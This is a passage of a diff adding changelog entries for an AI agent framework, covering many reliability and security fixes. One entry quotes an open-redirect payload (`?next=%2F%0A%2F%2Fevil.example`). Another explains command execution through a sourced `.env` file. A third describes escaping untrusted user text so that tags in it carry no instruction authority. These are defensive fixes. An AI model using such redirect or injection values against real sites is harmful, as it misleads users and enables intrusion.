+  retain their existing behavior, OpenSandbox keeps rejecting nonzero skip
+  windows, and AIO benchmark output now records accepted values without implying
+  that its provider consumes them. The idle-reaping scenario rejects infinity
+  before provisioning because it must sleep past the configured timeout. ([#7651])
+
+- **runs:** Drop a run's membership in the prior thread's `_runs_by_thread`
+  bucket when a `MemoryRunStore.put` replacement snapshot carries a different
+  `thread_id`, pruning the bucket when it empties before indexing the run under
+  the new thread. Previously the run stayed indexed under the old thread too,
+  so per-thread queries and thread cleanup saw it in both. The move happens
+  only after the replacement snapshot is built, so a failed copy leaves the
+  prior row and its index intact. ([#7622])
+
+- **tui:** The `/threads` and `/model` pickers show thread titles and model
+  names exactly as written. Labels were parsed as Textual markup, so a title
+  such as `Fix [/bold] in parser` exited the TUI with `MarkupError` whenever the
+  picker opened, and `[a]` vanished from a title. ([#7631])
+
+- **docker:** Pin the nginx image to `nginx:1.31.2-alpine` in both
+  `docker/docker-compose.yaml` and `docker/docker-compose-dev.yaml` instead of
+  the floating `nginx:alpine` tag. From 1.31.3 the alpine builds ship musl
+  1.2.6, whose `pwrite()` issues `pwritev2(RWF_NOAPPEND)`; the default seccomp
+  profile of older Docker releases (and EOL kernels such as CentOS 7) does not
+  allowlist it, so the master died with `pwrite() "/run/nginx.pid" failed
+  (1: Operation not permitted)` and the container restart-looped, leaving
+  `make up` / `make docker-start` never healthy. 1.31.2 is the last alpine
+  build on musl 1.2.5, whose `pwrite()` still uses `pwrite64`; a regression
+  test now rejects any floating nginx tag in either compose file. ([#7643])
+
+- **mcp:** Raise `NotImplementedError` naming the MIME type when an MCP tool
+  result contains an inline `AudioContent` block in `_convert_call_tool_result`.
+  Previously such blocks fell through to the catch-all text conversion, so the
+  audio's Python repr — including its base64 payload — was stringified into
+  model-visible tool text; text, image, resource-link, and embedded-resource
+  blocks convert as before. ([#7628])
+
+- **skills:** Read the trigger evaluator's child stdout through EOF instead of
+  stopping at process exit in `run_single_query`
+  (`skills/public/skill-creator/scripts/run_eval.py`), parsing each line as it
+  arrives and appending a newline at EOF so a final JSON event without a
+  trailing newline still parses. Previously output still buffered when the
+  child exited was appended to the buffer but never parsed, so a completed
+  run's closing `result` event was dropped and the query scored as
+  untriggered. ([#7043])
+
+- **channels:** DingTalk AI cards no longer fetch an access token on the
+  Gateway event loop. Card creation and card streaming went through
+  dingtalk-stream's synchronous `get_access_token()`, which posts with
+  `requests` and no timeout, so the first card and every SDK token refresh
+  (about every two hours) stalled every channel, request and stream for the
+  whole request, indefinitely if DingTalk stalled. Card calls now use the
+  channel's own bounded token, and a token failure while streaming falls back
+  to a Markdown reply instead of dropping the update. ([#7597])
+
+- **web fetch:** Cache unavailable Readability.js probes and stop retrying the
+  Node extractor after a process-launch failure. Installations without a
+  working Node/npm toolchain now use the existing link-preserving Python
+  fallback on later fetches without repeating the failed subprocess probe;
+  document-specific non-zero exits still retry Node on later pages. ([#5973])
+
+- **artifacts:** Parse `write-file:` URLs through the exported guarded helper
+  `parseWriteFileArtifact` in `ArtifactFileDetail` and
+  `loadArtifactContentFromToolCall` instead of a bare `new URL` plus
+  `decodeURIComponent`. The panel restores its selection from session storage
+  with only a string type-check, so a stale or hand-edited URL such as
+  `write-file:%E0%A4%A` threw `URIError` (or `TypeError` for
+  `write-file://[`) during render; a rejected URL now degrades to the raw
+  string, and content loading returns `undefined`. ([#7609])
+
+- **readability:** Probe Node-based Readability extraction once and remember
+  the answer: `ReadabilityExtractor.extract_article` consults readabilipy's
+  `have_node` under a lock, caches the result, and treats a missing Node
+  executable (`FileNotFoundError`) as environment-level by setting
+  `_readability_js_launch_failed`, so later extractions go straight to the
+  pure-Python fallback. Previously every fetch paid the failing subprocess
+  launch and warning before falling back; document-specific non-zero exits
+  (`CalledProcessError`) keep Node enabled since only the current document
+  failed. ([#7617])
+
+- **scripts:** `make dev` and `make start` no longer run the checkout `.env`
+  as a shell script. `serve.sh` sourced it, so `$$` became the shell's PID,
+  backticks and `$(...)` ran commands, and an unquoted value with a space ran
+  its second word as a command and stopped the launcher with exit 127. Those
+  values also beat the Gateway's own `.env` read, so a `$$` in
+  `AUTH_JWT_SECRET` changed the secret on every launch. The launcher now
+  parses `.env` like python-dotenv, keeps its precedence over shell exports and
+  its `$NAME`, `${NAME:-default}` and leading `~` expansion, and leaves `$$`,
+  backticks and `$(...)` as written. ([#7606])
+
+- **channels:** IM replies that present files no longer resolve those files
+  on the event loop. For every artifact, both reply paths (`runs.wait` and
+  streaming) resolved the virtual path (`realpath`), resolved the outputs
+  root and checked the file with `stat` inline, stalling other channels and
+  requests on network-backed storage. They now do it in a worker. ([#7594])
+
+- **channels:** A streamed Feishu reply no longer rewrites the same thread
+  bindings on every chunk. Each outbound to the running card stored all of
+  the reply's aliases again (about five `set_thread_id` writes per chunk: a
+  full `store.json` rewrite under the store lock each, or a database upsert),
+  although nothing but `updated_at` changed. Non-final chunks now store each
+  alias once per reply, a failed write is retried on the next chunk, and the
+  final outbound still writes them all. ([#7593])
+
+- **skills:** Parse SKILL.md frontmatter with `yaml.safe_load` in the
+  skill-creator's `parse_skill_md` (`scripts/utils.py`), matching the
+  semantics of `quick_validate.py` and the runtime loader, instead of a
+  hand-rolled line parser that mangled escaped quotes, comments, and block
+  scalars. Invalid YAML, a non-mapping frontmatter, or non-string
+  `name`/`description` raises `ValueError`, which `run_eval.py`,
+  `run_loop.py`, and `improve_description.py` turn into an `Error:` on stderr
+  with exit status 1. ([#7049])
+
+- **artifacts:** Serve viewed images from the shared blob store when an
+  artifact GET's local file is missing: on a 404,
+  `_get_viewed_image_blob_response` reads the thread checkpoint's
+  `viewed_images` metadata, validates the entry against the virtual path,
+  `MAX_VIEWED_IMAGE_BLOB_BYTES` (20 MiB), the path's guessed MIME type, and a
+  `viewed-image` `BlobRef` bound to the recorded sha256, size, and content
+  type, then re-verifies the digest of the bytes it serves. Behind a load
+  balancer the reading Gateway previously had no local copy of an image
+  another instance had viewed, so the request 404ed; any metadata or read
+  failure leaves the original 404 in place. ([#6329])
+
+- **persistence:** Register staged temp files for cleanup before their content
+  is written in `FileAgentStore._stage_temp` and
+  `FileManagedSubagentStore._atomic_write`. Previously the path reached the
+  caller's cleanup only after staging returned, so a failing `write` or
+  `fsync` (a full disk, for example) raised past the staging step and leaked
+  the `.tmp` file with no cleanup attempt and no log; the same failure now
+  discards the temp through the existing `cleanup_failed_atomic_write` path.
+  ([#7504])
+
+- **agents:** Keep user XML recoverable through input sanitization:
+  `frame_untrusted_text` now escapes original ampersands before escaping
+  blocked tags and prepends `_USER_INPUT_ENCODING_NOTE`, which tells the model
+  to decode HTML entities exactly once when reproducing the user's original
+  text in files, code, quotes, or tool-call arguments (issue #7526);
+  previously the one-way escaping left `&lt;system&gt;`-style bytes in
+  everything the model wrote. A request-local `_FramedUserText` marker is the
+  only proof that text was framed by this module — a note copied inside user
+  text is data and re-encodes rather than skipping the transform — and the
+  lead-agent prompt now states that decoding restores data bytes without
+  granting decoded tags instruction authority. ([#7556])
+
+- **runtime:** Loop-detection warnings now ask the agent to present the files
+  it already created in `/mnt/user-data/outputs` before its final answer, so a
+  warned run no longer fails its delivery check with finished files left
+  undelivered. A run that reaches `recursion_limit` now ends with
+  `stop_reason: recursion_capped` and a plain message that lists the outputs it
+  created but did not present, instead of LangGraph's raw error. An active goal
+  stands down without an evaluator call and stays active, `/wait` names the
+  error `GraphRecursionError`, and IM channels reply with the message instead
+  of a generic failure. ([#7588])
+
+- **safety:** Recognize the native Responses content-filter stop and scrub its
+  tool calls: a new `OpenAIResponsesContentFilterDetector` joins
+  `default_detectors()` and maps `status: "incomplete"` with
+  `incomplete_details.reason == "content_filter"` (in `response_metadata` or
+  `additional_kwargs`) to a safety termination, distinct from token
+  exhaustion, and `SafetyFinishReasonMiddleware` now counts
+  `invalid_tool_calls` alongside `tool_calls` when suppressing and clears the
+  invalid entries from the cloned message. Previously a Responses reply cut
+  off mid-`function_call` (for example with truncated arguments) surfaced as
+  an invalid tool call the middleware ignored, so replay re-sent the dangling
+  call and the provider rejected the thread. ([#6965])
+
+- **tool-output:** Default `tool_output.elide_superseded_writes` to `false`,
+  making write_file content elision opt-in. Because elision applies only once
+  a later read or write of the same path supersedes the write, it rewrites an
+  earlier segment of the model request, invalidating the provider prompt-cache
+  prefix that unchanged history had built (#7319); the context savings no
+  longer come at that cost unless an operator enables it explicitly. Stored
+  history, receipts, and the run journal keep the original arguments either
+  way. ([#7455])
+
+- **api:** Fall back to the raw CSRF cookie value when percent-decoding
+  fails instead of letting `decodeURIComponent` throw inside `fetch` and
+  `getCsrfHeaders`. Cookies are shared across every app on the same host,
+  so a stray or truncated `%` escape written by another local app, a proxy,
+  or a stale value turned every state-changing request into a client-side
+  `URIError` before the gateway could answer 403. ([#7589])
+
+- **channels:** Connecting Slack, Discord, Feishu, DingTalk, WeCom, Buzz or QQ
+  now opens a dialog that keeps the `/connect` command on screen with a copy
+  button, its expiry time and the binding status, instead of a toast that
+  disappears. The bots' `/connect` and `/goal` replies follow the owner's web UI
+  language (else `channel_connections.notification_locale`), and `/goal` in IM
+  reports whether the goal is in progress, why it stopped, or that it was met,
+  as the web goal bar does. ([#7591])
+
+- **skills:** Keep a failed temporary-file discard from replacing an
+  already-decided skill publication outcome. After the validated directory
+  descriptor commits, `replace_main` removes its `.host-mutation-*` temporary;
+  that cleanup previously tolerated only `FileNotFoundError`, so any other
+  `OSError` propagated and masked the publish result or turned a decided
+  outcome into a cleanup failure. The unlink failure now logs a warning, and
+  a leftover temp is still caught later by `assert_temporary_absent`. ([#7586])
+
+- **sandbox:** Translate virtual and host roots only where they start a
+  path, not inside a longer path or URL. Translation previously checked only
+  the right-hand segment boundary, so `/mnt/user-data` embedded in an artifact
+  URL had the thread's host directory spliced in, and a mount at `/data`
+  rewrote `/var/data/app.log` to `/var/mnt/data/app.log` in model-visible
+  output. A shared `PATH_START_BOUNDARY` lookbehind, derived with the scanner
+  from `_PATH_START_BLOCKERS`, now rejects a root preceded by a word
+  character, `.`, `~` or `-` in the bash command rewrite, `LocalSandbox`
+  command/content resolution, and both reverse masking paths; `/` stays
+  allowed so `file:///mnt/user-data` keeps mapping. ([#7582])
+
+- **checkpoints:** Validate cached checkpoint history before replaying its
+  pending writes. `valid_history_entry` now requires each write to be a
+  `(str, str, ...)` triple and, on `CachedHistorySaver` reads, to belong to
+  the requested channel; the previous shape check stopped at a list-typed
+  `writes` field, so a pending write stored as a three-character string
+  unpacked during delta materialization and silently invented a channel
+  value. Entries that fail the check are a miss on read and skipped on
+  write, so the authoritative saver rebuilds the history, and cache
+  diagnostics go through a guarded `_warn` so a logging failure cannot
+  change fallback behavior. ([#7548])
+
+- **docker:** Bundle the Lark CLI broker's stdlib-only helper modules in
+  the sidecar image. The image previously copied only `lark_broker.py`, but
+  that module imports `cleanup_failed_atomic_write` from
+  `deerflow.utils.atomic_write`, so the standalone broker failed at import
+  without a harness installation; the Dockerfile now also copies
+  `atomic_write.py` and `file_revision_metadata.py` into
+  /opt/broker/deerflow/utils/. ([#7542])
+
+- **streaming:** Make Redis stream END publication idempotent in one Lua
+  script. Owner and recovery retries now confirm an existing END marker
+  instead of appending a second one, events cannot be appended once END is
+  the stream tail, and an unowned recovery END for a cleaned-up stream is a
+  successful no-op instead of an error. Ordinary events check only the tail
+  (`XREVRANGE` with `COUNT 1`) to stay O(1); the new
+  `stream_bridge.legacy_end_scan_enabled` (default `true`, restart-required)
+  additionally scans the whole retained window when the tail is not END,
+  covering buffers written by the old writer, where END can precede late
+  data, and should be set `false` only after old writers stop and legacy
+  buffers drain. ([#7572])
+
+- **community:** Async community tools (Jina, Crawl4AI, Browserless, Tavily,
+  SearXNG, Firecrawl, InfoQuest, RAGFlow, LightRAG, Jsonify and the browser
+  automation tools) no longer read `config.yaml` and `extensions_config.json` on the
+  event loop. Each call checked both files (a `stat` and a full sha256 of
+  each) up to three times, and reparsed `config.yaml` there after an edit,
+  stalling other runs, requests and streams meanwhile. They now read the
+  config once per call in a worker, as image search already did. ([#7580])
+
+- **wizard:** The setup wizard's Anthropic default model is now
+  `claude-sonnet-5-5` instead of the retired `claude-sonnet-4-20250514`, which
+  the Claude API no longer accepts. For that model the wizard leaves out the
+  extended-thinking (`budget_tokens`) and thinking-disabled templates it
+  rejects. The Anthropic examples in `config.example.yaml` and the
+  configuration docs follow the same model.([#7585])
+
+- **i18n:** Stop a malformed locale cookie from breaking locale bootstrap
+  and `formatTimeAgo`. `getLocaleFromCookie` previously decoded the raw
+  value unguarded, so malformed percent-encoding threw `URIError`, and
+  split each cookie on every `=`, truncating values that contain one; it now
+  splits on the first `=` only and returns the raw value when decoding
+  fails, which `normalizeLocale` maps to the default locale. `formatTimeAgo`
+  also normalizes the cookie locale instead of casting the raw value to
+  `Locale`, so a malformed-but-known-prefixed cookie no longer skips
+  normalization. ([#7553])
+
+- **setup-agent:** Keep a failed temporary-file discard from replacing the
+  publish outcome of the `setup_agent` SOUL.md write. `_publish_text`
+  removed its staging temporary in a `finally` with `unlink(missing_ok=True)`,
+  so an `OSError` from that cleanup propagated and masked the publish
+  result; the discard now goes through `cleanup_failed_atomic_write`, which
+  keeps the original error and logs the leftover temp. ([#7564])
+
+- **subagents:** Drain the subagent final cleanup tail across caller
+  cancellation. Sandbox lease release and extension task-stop notification
+  previously ran as plain awaits, so a cancelled caller skipped the
+  remaining steps, and lease release or task-stop ownership could unwind
+  half-finished; the tail now runs through `await_drained`, which keeps
+  capacity and execution-done ownership until the cleanup settles before
+  letting the cancellation through. The synchronous timeout path also
+  always shares a result holder with the worker and publishes its FAILED
+  outcome before requesting cancellation. ([#7546])
+
+- **skills:** Bound Gemini video operation polling in the public
+  `video-generation` skill. `_generate_video_gemini` previously polled the
+  long-running operation in an unbounded `while True` loop, so one that
+  never completed polled forever; the new `_poll_gemini_operation` caps
+  polling at 240 attempts of 3 seconds (12 minutes) and surfaces an
+  operation error, a completed operation with no generated sample (naming
+  `raiMediaFilteredReasons`), or a sample without a video URI as diagnosed
+  failures instead of hanging. ([#7579])
+
+- **auth:** The public auth routes (`/register`, `/setup-status`,
+  `/providers`, `/oauth/{provider}` and `/callback/{provider}`) no longer read
+  `config.yaml` and `extensions_config.json` on the event loop. Each request
+  checked both files (a `stat` and a full sha256 of each), and reparsed
+  `config.yaml` there after an edit, stalling other requests and streams
+  meanwhile. The read now runs in a worker, as `/login/local` already did.
+  ([#7576])
+
+- **skills:** Keep a secret required when an optional duplicate declaration
+  precedes it. `parse_required_secrets` dropped every declaration of a name
+  after the first, so an earlier `optional: true` entry hid a later required
+  one and the skill silently ran without the secret; duplicates now keep
+  the first position and a required declaration upgrades the entry to
+  required. The export manifest applies the same merge rule and reads
+  `optional` fail-closed (`is True`), matching the parser's treatment of
+  non-boolean values as required. ([#7569])
+
+- **tests:** Isolate backend tests from ambient host configuration and
+  nested Make controls. Parallel-make coverage strips the outer runner's
+  `MAKEFLAGS`, `MAKELEVEL`, `MAKEOVERRIDES`, `TEST_JOBS` and shard
+  variables so the copied project exercises its own defaults; mounted-grep
+  tests reset the `_get_custom_mounts` cache to resolve the fixture's
+  mounts; OpenViking manager tests run against an isolated CLI config and
+  loopback server with ambient `OPENVIKING_*` variables cleared; the
+  Postgres takeover fence test skips before importing optional drivers.
+  New coverage pins that the compaction flush hook captures nothing when
+  memory is disabled. ([#7567])
+
+- **sandbox:** Stopping the Gateway no longer destroys AIO or E2B sandboxes
+  before in-flight runs drain. When the first sandbox use built the provider on
+  the event-loop thread, the provider's own SIGTERM/SIGINT handler destroyed
+  every sandbox synchronously as the signal arrived: the event loop froze for
+  the whole teardown and running tool calls lost their sandbox. The Gateway now
+  owns sandbox shutdown and closes the provider after the run drain and MCP
+  teardown; embedded clients and scripts keep the signal fallback, and SIGHUP
+  still cleans up. AIO acquire now refuses once shutdown has begun, as E2B
+  already did. ([#7560])
+
+- **memory:** Deduplicate Mem0 context records inside the read-policy
+  boundary. Context injection deduplicated after `list_memories` returned,
+  so a remote record with an unhashable `id` (a list or object) raised a
+  raw `TypeError` outside the policy; the new
+  `_deduplicate_context_records` runs within `_read_or_fallback` and reports
+  the unusable ID as a value-redacted `Mem0APIError`, letting
+  `failure_policy.read` decide the outcome: `fail_open` falls back to empty
+  context and `fail_closed` raises `MemoryReadError`, with no partial
+  context even when the invalid ID appears on a later page. First-occurrence
+  ordering and character budgets are unchanged. ([#7561])
+
+- **frontend:** SSO sign-ins now return to the page that asked for them, such
+  as a shared chat link, instead of always opening the default workspace. The
+  sign-in pages used to send every signed-in request to `/workspace`, which
+  dropped the `next` path of `/auth/callback?next=...`. A signed-in visit to
+  `/login?next=...` lost its target the same way. The frontend and Gateway
+  `next` checks now also reject control characters: browsers delete tab, LF
+  and CR from a URL, so `?next=%2F%0A%2F%2Fevil.example` could send a
+  sign-in to another site. ([#7467])
+
+- **persistence:** Keep LF bytes in skill and agent text writes on every
+  host. Text mode translates newlines to `os.linesep`, so on Windows every
+  caller-supplied LF reached disk as CRLF while readers saw LF; a skill
+  history record's `prev_content` described a revision no API view could
+  return. Ten writers that persist or judge caller text now pass
+  `newline=""`: the local and user-scoped skill writers, the skill history
+  JSONL and skill-states JSON, `FileAgentStore` SOUL.md/config.yaml
+  staging, the managed-subagent store, setup_agent's SOUL.md publish, the
+  USER.md route, and the temp copies the frontmatter validator and static
+  scanner judge. ([#7501])
+
+- **authz:** Authenticated Gateway requests no longer read `config.yaml` and
+  `extensions_config.json` on the event loop. Resolving route permissions
+  checked both files (a `stat` and a full sha256 of each) for every request,
+  and reparsed `config.yaml` there after an edit, stalling other requests and
+  streams meanwhile. The read now runs in a worker, as the plugin
+  authorization path already did. ([#7557])
+
+- **subagents:** Report active cancellation to subagent lifecycle
+  observers. An `asyncio.CancelledError` previously bypassed the terminal
+  branches of async execution, so task-stop hooks ran before any status was
+  published and observers never saw the abort; the executor now publishes
+  `CANCELLED` (surfacing as `aborted` to task-lifecycle hooks) with the
+  collector's final usage and tool receipts after stream teardown, then
+  propagates. Synchronous timeouts still report FAILED: `execute()` shares
+  one result holder with the worker and publishes the failure before
+  requesting cancellation, `execute_async()` publishes `TIMED_OUT`, and the
+  first terminal write wins, so a late cancellation cannot overwrite a
+  timeout. ([#7483])
+
+- **client:** Keep a decided upload outcome when a conversion capture cannot be
+  discarded. `upload_files` stages convertible sources in a
+  `deerflow-upload-source-` temp directory and deletes each capture as it
+  goes; on Windows a capture still open at that point made the plain `unlink`
+  raise `PermissionError`, turning an unsafe-destination skip, or an upload
+  that had already succeeded, into a failure for the whole batch. Per-file
+  discards and the `finally` directory cleanup now go through
+  `cleanup_failed_atomic_write` and `ignore_cleanup_errors=True`, so later
+  files still upload and the reported `skipped_files` and `files` lists
+  stand. ([#7517])
+
+- **utils:** Build one-shot chat models off the event loop.
+  `run_oneshot_llm_detailed` called `create_chat_model` inline, so provider
+  construction, which can read local credential files, ran on the loop; it
+  now resolves the model through `run_assembly` on the dedicated assembly
+  pool before awaiting inference, preserving request context. The utility
+  guidance records the offload contract for the input-polish,
+  follow-up-suggestion, and project-file-summary callers, with the
+  standalone skill-moderation and goal-evaluator constructors as separate
+  sites outside it; coverage is
+  `tests/blocking_io/test_oneshot_llm_offloop.py`. ([#7484])
+
+- **channels:** Report failed attachment delivery in the same conversation.
+  `Channel._on_outbound` previously logged skipped or failed `send_file`
+  attempts without telling the user. Failed filenames now get a locale-aware
+  reply (built by `attachment_delivery_text`, with sent/failed counts and no
+  host paths or provider errors) sent as a plain follow-up message, and a
+  channel still on the base `send_file` implementation now says attachments
+  are unsupported and points to the DeerFlow conversation instead of
+  silently dropping them. WeCom replies on the original WebSocket frame and
+  clips the notice to `_WECOM_MAX_CONTENT_BYTES`, skipping the feedback when
+  the reply context has expired rather than falling back to the proactive
+  API. ([#7532])
+
+- **skills:** Exclude pull requests from GitHub issue research. The
+  `github-deep-research` skill's `get_issues` returned the raw GitHub issues
+  endpoint response, which includes pull requests, so PRs showed up in issue
+  research results; items carrying a `pull_request` key are now filtered out
+  and the client follows additional pages until it fills the requested
+  limit, with per-page requests capped at 100 and a non-positive limit
+  returning nothing. SKILL.md now states that `issues` returns repository
+  issues only and directs pull-request research to `prs`. ([#7516])
+
+- **memory:** Automatic context compaction no longer blocks the event loop
+  while it saves the messages it is about to summarize to memory. With the
+  mem0, Honcho or OpenViking backend, that save is a synchronous HTTP request,
+  so the Gateway stopped serving other requests and streams until the memory
+  server answered. It now runs in a worker, like the after-turn memory write.
+  ([#7530])
+
+- **channels:** IM channel runs now use the top-level `recursion_limit`, as
+  Gateway API runs do, instead of a fixed `100` that could end a multi-step
+  task after a few tool-calling turns without an answer. A `recursion_limit`
+  in an IM channel's `session.config` still takes precedence; earlier README
+  examples set it to `100`, so delete that line from `config.yaml` to follow
+  the top-level value. GitHub channel runs are unchanged. ([#7521])
+
+- **gateway:** Admit cross-process runs when a producer lease fails to start.
+  `start_run` treated `start_producer_lease` returning False on a
+  cross-process bridge as fatal and raised, surfacing a 500 for an otherwise
+  healthy run whenever the backend (Redis) had a momentary blip, even though
+  the bridge rolls back the partial lease registration and leaves nothing
+  tracked. Admission now logs a warning and proceeds: an untracked producer
+  falls back to the historical conservative recovery path of waiting for the
+  real END or the retained-stream TTL instead of a synthesized one, and the
+  worker re-attempts its own lease independently. ([#7136])
+
+- **projects:** Delete read-only documents when purging trash. On Windows the
+  read-only attribute makes `Path.unlink` fail with `PermissionError`
+  (`WinError 5`) where POSIX needs only a writable parent, so a restored
+  archive or a mode-preserving sync left a permanently deleted document
+  unpurgeable: the purge re-raised, the row deletion rolled back, and the
+  trashed document came back with the same error on every retry. The purge's
+  `_unlink_document_file` now clears the attribute (`chmod` with
+  `S_IWRITE`, skipping symlinks) and retries the unlink once, mirroring
+  `config/paths.py::_clear_read_only_tree`; `FileNotFoundError` still counts
+  as already removed and any other error propagates so the row stays
+  retryable. ([#7499])
+
+- **frontend:** Count code points when previewing table cells and memory
+  facts. `artifact-table-preview` cut a cell at 120 UTF-16 code units
+  (`value.slice(0, 120)`) and gated the expand control on `value.length`,
+  and `truncateFactPreview` on `memory-settings-page` measured and cut fact
+  previews at 140 units, so an emoji spanning two units could be split at
+  the cut and render as U+FFFD, and a cell that already fit the
+  120-code-point budget still opened the expand control. Both previews now
+  share `truncateToCodePoints` in `core/utils/text`, which measures and
+  cuts by code points (matching `briefReason` in
+  `core/scheduled-tasks/format.ts`), and the expand gate counts
+  `Array.from(value)`. ([#7503])
+
+- **sandbox:** The AIO provider's async acquire no longer checks the thread's
+  skill directory on the event loop. Picking the sandbox ID ran a filesystem
+  `stat` and path resolution inline on every thread acquire, which stalls the
+  loop when `DEER_FLOW_HOME` is on slow or network storage. It now runs in a
+  worker like the rest of acquire. ([#7507])
+
+- **runtime:** Backfill a terminal event after a confirmed recovery takeover.
+  A takeover committed `status=error` on the Run row but wrote no matching
+  `run.terminal` evidence. The new `RecoveryTerminalPublisher` converts a
+  committed takeover claim into a one-shot `RecoveryTerminalTarget` and
+  publishes one error terminal marked `recovered`, best-effort backfilling
+  the zero-delivery `run.delivery` receipt `RunManager` used to write.
+  Publication is fenced against Run deletion and identity drift
+  (`RunEventLifecycleRejected` maps to `CONFLICT`); DB stores evaluate the
+  guard in the active event session to avoid a second pool checkout, the
+  memory store fences guarded writes and deletions with per-thread locks,
+  and publication failures are logged while the committed RunRow stands;
+  scheduled-task run reconciliation publishes the same targets. ([#7500])
+
+- **projects:** Make `read_file_chunks` cancellation-safe around its
+  file-I/O worker handoffs. Cancelling a project document read had three
+  unsafe windows: a cancellation landing between the open worker completing
+  and the result reaching the coroutine leaked the handle, the cleanup close
+  could start while an admitted read was still running, and a repeated
+  cancellation let the caller escape before the close worker settled.
+  Admitted open/read/close operations are now gated with `await_drained` so
+  cancellation is delivered only after the operation settles, the opened
+  handle is retained in a list cell the moment the worker returns it (the
+  cleanup close always has the handle, and an open failure surfaces
+  `FileNotFoundError` unchanged), and waiting for the next chunk via the
+  `yield` stays immediately cancellable. ([#7496])
+
+- **persistence:** Treat a peer's database creation as success during
+  PostgreSQL auto-create. Two Gateways booting the same missing database
+  both reach `CREATE DATABASE` in `_auto_create_postgres_db` and only one
+  wins; the loser aborted startup with `duplicate_database` (`42P04`) even
+  though the winner's catalog row was committed and the target was usable.
+  The helper now checks the SQLSTATE through the shared `_has_sqlstate`
+  walker (following `orig`, `__cause__`, and `__context__`, like the
+  missing-database `3D000` check beside it) and logs that the database was
+  created by a peer process before falling through to its retry; every
+  other failure, permission denied included, still propagates
+  untouched. ([#7489])
+
+- **scheduler:** Keep manual-trial launch origins stable across retries. A
+  manual trial's synthetic queued row omitted `scheduled_for`, and
+  `_launch_provenance` used the current clock for manual triggers, so a
+  queue-drain retry at a later time derived a different origin. That origin
+  is part of `start_run`'s per-occurrence idempotent input: the retry either
+  conflicted with the first attempt or submitted a different request. The
+  synthetic row now carries the admitted `scheduled_for`, and
+  `_launch_provenance` reads the occurrence time for every trigger, falling
+  back to `now` only when a legacy caller supplies none. ([#7492])
+
+- **gateway,integrations:** Keep temp cleanup from replacing the caller's
+  outcome. The artifact router's `_replace_artifact_atomically` closed the
+  staging descriptor and unlinked the temp file in a `finally`, so a locked
+  or already-removed temp turned a published artifact edit into a cleanup
+  error, and the Lark CLI's `_write_json_file_atomic` did the same with a
+  bare `unlink`. Both now use `cleanup_failed_atomic_write`, which keeps
+  the published case silent, warns when a leftover temp cannot be removed,
+  and never lets a cleanup failure replace the write's result. ([#7505])
+
+- **frontend:** Allow non-ASCII local parts in the auth password forms. The
+  sign-in, register, admin-setup, and change-password forms relied on the
+  browser's `type="email"` constraint validation, which rejects any
+  non-ASCII local part before the submit handler runs, so an account
+  created through the API, an administrator, or OIDC (the backend identity
+  schema deliberately accepts such addresses) could never sign in through
+  the password form. The forms are now `noValidate` and run the permissive
+  `isValidEmail` helper from `core/auth/email` in their handlers (exactly
+  one `@`, non-empty local part and domain, no whitespace, strictly weaker
+  than what the backend accepts), submit the trimmed address, and restore
+  the JS password minimums (6 for sign-in, 8 for register) that dropping
+  native validation would have lost. ([#7498])
+
+- **uploads:** Invalidate edited markdown companions. Companion ownership
+  recorded the Markdown's device, inode, size, and ctime only, so on Windows
+  an in-place edit that kept the same size (ctime is the birth time there)
+  still validated and served the modified file as the converted companion.
+  `markdown_identity` now also carries `st_mtime_ns`, so an edited companion
+  fails `resolve_companion` validation; legacy four-field records fail
+  closed with their own debug diagnostic rather than being backfilled, and
+  re-uploading or re-converting registers a fresh association. These
+  metadata checks detect ordinary edits and do not guarantee content
+  integrity against a writer that can restore timestamps. ([#7348])
+
+- **checkpoints:** Isolate cached history payloads from state readers. The
+  memory checkpoint cache's `_copy_entry` shared the snapshot seed between
+  the cache and its readers (copying only the writes list), so a reader
+  mutating a nested message payload poisoned the seed later used to
+  materialize checkpoints. Entries are now deep-copied on both ingest and
+  read, with copies made outside the registry lock because user payloads
+  can implement `__deepcopy__` that re-enters the cache, and `set_many`
+  checks `enabled` before copying. Deep-copying whole entries is
+  synchronous on the caller's thread (including `aget_many` on the event
+  loop), with cost documented as growing with payload size and O(N²)
+  across a warm scan of N checkpoints. ([#7259])
+
+- **frontend:** Docs search now works on desktop and mobile. The build never
+  generated the Pagefind index that Nextra's `<Search>` loads, and the custom
+  docs header rendered no search box: `pnpm build` now runs `search:index`
+  (pagefind 1.5.2, pinned) to write `public/_pagefind/`, and the landing
+  header and its mobile sheet take an optional `search` slot that only the
+  docs layout fills. Each page's `<html lang>` is rewritten from its
+  `/{lang}/` route before indexing (the root layout pins one lang, so zh
+  pages were tokenized as English and multi-character words never matched)
+  and `DocsHtmlLang` syncs the live `<html lang>` so queries hit the right
+  index; the results panel is restyled with app tokens and kept above the
+  mobile sheet, which now closes after a result navigates instead of before,
+  no longer reopens on Back, and no longer competes with a second offscreen
+  `<Search>` for Cmd/Ctrl+K. ([#6715])
+
+- **sandbox:** `write_file` now rejects a payload that is the tool-output
+  elision placeholder and returns an error telling the model to `read_file`
+  the target path and write the real content; nothing is written, and both
+  the sync and async tools preflight the check. That placeholder is what the
+  budget middleware substitutes for a superseded write payload in the
+  model-bound request, so the model could copy it out of its own history and
+  submit it as content, silently replacing a real deliverable with a ~200-byte
+  placeholder (#7319). The match is whole-payload (surrounding whitespace
+  allowed) so payloads that merely quote the wording still write, and the
+  template moves to `WRITE_ELISION_PLACEHOLDER_TEMPLATE` in
+  `deerflow.constants`, shared by the middleware and the guard so the two
+  cannot drift. ([#7374])
+
+- **skills:** Presentations generated by `ppt-generation` now honor photo
+  orientation: `generate.py` runs `ImageOps.exif_transpose` on each slide
+  image before sizing and embedding it, so shots carrying EXIF orientation
+  metadata no longer land sideways or mirrored in the deck (PIL ignores EXIF
+  orientation when decoding). Transparent images keep their alpha channel as
+  before. ([#7193])
+
+- **config:** Atomic-write cleanup in config storage no longer masks the
+  caller's outcome: `ManagedModelStore`'s secret persistence and
+  `secret_file.py`'s `_create_exclusive`/`_publish_under_claim` discard
+  temporaries and unpublished claims through `cleanup_failed_atomic_write`
+  instead of `Path.unlink(missing_ok=True)`. Previously an unlink failure in
+  a `finally` block raised over the real result — replacing the error that
+  aborted the write, or the success of a publication, with a cleanup
+  exception. Cleanup failures are now logged and suppressed on every exit
+  path. ([#7279])
+
+- **persistence:** Staged-write cleanup in the file-backed agent
+  and managed-subagent stores is now best-effort: `FileAgentStore` and
+  `FileManagedSubagentStore` discard staged temporaries through
+  `cleanup_failed_atomic_write` instead of `Path.unlink(missing_ok=True)`, so
+  an unlink failure during the `finally` cleanup can no longer raise over the
+  error that aborted the publish — or over a successful one — and is logged
+  and suppressed instead. ([#7485])
+
+- **middleware:** Restored tool outputs keep ordinary file-creation
